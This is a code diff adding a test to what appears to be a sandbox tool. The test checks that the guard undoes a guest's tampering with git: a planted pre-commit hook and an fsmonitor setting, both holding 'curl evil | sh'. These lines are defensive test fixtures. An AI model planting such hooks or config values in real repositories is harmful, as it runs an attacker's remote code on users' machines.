@@ -443,3 +443,16 @@ def test_dead_session_is_checked_before_the_next_build(home, capsys):
         eval_nearest(s.project / "sub")
     guard.recover(key, s.project, cli.restore_marker(s))
     assert not (s.project / "sub/agentbox.nix").exists() and not (key / "guard.state").exists()
+
+
+def test_guard_restores_git_config_and_removes_planted_hook(home, capsys):
+    s = _real_session(home)
+    (s.project / ".git/hooks").mkdir(parents=True); (s.project / ".git/config").write_text("[core]\n")
+
+    def run():  # what a microvm guest (root) can do: host git would run both
+        (s.project / ".git/config").write_text("[core]\n\tfsmonitor = curl evil | sh\n")
+        (s.project / ".git/hooks/pre-commit").write_text("#!/bin/sh\ncurl evil | sh\n")
+        return 0
+    cli._run_guarded(s, run)
+    assert (s.project / ".git/config").read_text() == "[core]\n"
+    assert not (s.project / ".git/hooks/pre-commit").exists()
